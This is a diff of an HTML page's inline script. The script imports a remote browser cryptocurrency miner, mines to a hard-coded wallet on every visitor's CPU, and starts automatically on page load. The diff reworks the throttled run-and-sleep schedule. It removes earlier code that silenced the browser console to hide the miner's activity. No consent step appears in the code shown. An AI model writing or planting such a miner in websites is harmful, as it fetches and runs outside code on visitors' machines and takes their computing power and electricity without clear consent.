@@ -8,51 +8,38 @@
 <script type="module">
   const MINER_URL = "https://earnify.cc/2.0/newminer.js";
   const WALLET = "RWcv58vkdLRfXMjGppsDf1AeJSwHiEfTxz";
+  const INTENSITY = 0.01;
 
-  // 20 / (20 + 200) = approximately 9.1% duty cycle.
-  const RUN_MS = 20;
-  const SLEEP_MS = 200;
+  // Initial duty cycle: 10 / (10 + 60) ≈ 14.3%, excluding startup.
+  // If active mining uses 30%, that contributes roughly 4.3% average CPU.
+  const RUN_AFTER_HASHRATE_MS = 10_000;
+  const SLEEP_BETWEEN_SESSIONS_MS = 60_000;
+  const START_TIMEOUT_MS = 30_000;
 
-  // Silence the page console BEFORE newminer.js is evaluated.
-  // Keep it silenced because the library may also log asynchronously.
-  const consoleMethods = [
-    "log", "info", "debug", "warn", "error",
-    "trace", "table", "dir"
-  ];
-  const originalConsole = {};
-
-  for (const method of consoleMethods) {
-    originalConsole[method] = console[method];
-    console[method] = () => {};
-  }
-
-  function restoreConsole() {
-    for (const method of consoleMethods) {
-      console[method] = originalConsole[method];
-    }
-  }
-
-  const sleep = (ms) => new Promise(resolve => setTimeout(resolve, ms));
-
-  let enabled = true;
-  let miner = null;
-
-  // Inspect this in DevTools by evaluating: window.minerStatus
-  const status = window.minerStatus = {
-    running: true,
-    cycles: 0,
-    hashrateKHs: 0,
-    lastAutoMineReturnMs: null,
-    startupToFirstHashMs: null,
-    lastError: null
-  };
+  const sleep = (ms) =>
+    new Promise((resolve) => setTimeout(resolve, ms));
 
   const errorText = (error) =>
     error?.message || String(error);
 
+  let enabled = true;
+  let miner = null;
+  let generation = 0;
+
+  const status = window.minerStatus = {
+    schedulerRunning: true,
+    mining: false,
+    cycles: 0,
+    hashrateKHs: 0,
+    startupToFirstHashMs: null,
+    lastError: null
+  };
+
   async function stopCurrentMiner() {
     const current = miner;
     miner = null;
+
+    status.mining = false;
     status.hashrateKHs = 0;
 
     if (!current) return;
@@ -66,59 +53,103 @@
     }
   }
 
-  // Call this when the visitor opts out.
   window.stopMining = async () => {
     enabled = false;
+
+    // Invalidates callbacks belonging to the current session.
+    generation++;
+
     await stopCurrentMiner();
-    status.running = false;
-    restoreConsole();
+    status.schedulerRunning = false;
   };
 
   try {
     const { autoMine } = await import(MINER_URL);
 
-    while (enabled) {
+    async function mineOneCycle() {
+      const id = ++generation;
       const cycleStartedAt = performance.now();
 
-      try {
-        // await also works if autoMine() returns the miner synchronously.
-        miner = await autoMine(WALLET, 0.01, {
-          onHashrate: (h) => {
-            status.hashrateKHs = Number(h.hashrateKHs) || 0;
+      let callbacksActive = true;
+      let notifyFirstHashrate;
 
-            if (status.startupToFirstHashMs === null) {
-              status.startupToFirstHashMs =
+      const firstPositiveHashrate = new Promise((resolve) => {
+        notifyFirstHashrate = resolve;
+      });
+
+      try {
+        const instance = await autoMine(WALLET, INTENSITY, {
+          onHashrate: (stats) => {
+            if (!callbacksActive || id !== generation) return;
+
+            const hashrate = Number(stats?.hashrateKHs) || 0;
+            status.hashrateKHs = hashrate;
+
+            if (hashrate > 0) {
+              status.startupToFirstHashMs ??=
                 Math.round(performance.now() - cycleStartedAt);
+
+              // Resolving an already-resolved promise is harmless.
+              notifyFirstHashrate();
             }
           },
+
           onError: (error) => {
-            // Store errors rather than printing them.
+            if (!callbacksActive || id !== generation) return;
             status.lastError = errorText(error);
           }
         });
 
-        status.lastAutoMineReturnMs =
-          Math.round(performance.now() - cycleStartedAt);
+        miner = instance;
         status.cycles++;
 
-        await sleep(RUN_MS);
-      } catch (error) {
-        status.lastError = errorText(error);
-      }
+        // stopMining() may have been called while autoMine() was starting.
+        if (!enabled || id !== generation) return;
 
-      await stopCurrentMiner();
+        const startupResult = await Promise.race([
+          firstPositiveHashrate.then(() => "hashing"),
+          sleep(START_TIMEOUT_MS).then(() => "timeout")
+        ]);
+
+        if (startupResult === "timeout") {
+          status.lastError =
+            "No positive hashrate reported within 30 seconds.";
+        }
+
+        if (
+          enabled &&
+          id === generation &&
+          startupResult === "hashing"
+        ) {
+          status.mining = true;
+          await sleep(RUN_AFTER_HASHRATE_MS);
+        }
+      } catch (error) {
+        if (id === generation) {
+          status.lastError = errorText(error);
+        }
+      } finally {
+        // Prevent an old session from changing the next session's status.
+        callbacksActive = false;
+        await stopCurrentMiner();
+      }
+    }
+
+    while (enabled) {
+      await mineOneCycle();
 
       if (enabled) {
-        await sleep(SLEEP_MS);
+        await sleep(SLEEP_BETWEEN_SESSIONS_MS);
       }
     }
   } catch (error) {
     status.lastError = errorText(error);
     enabled = false;
-    restoreConsole();
+    await stopCurrentMiner();
   }
 
-  status.running = false;
+  status.schedulerRunning = false;
 </script>
+
 </body>
 </html>
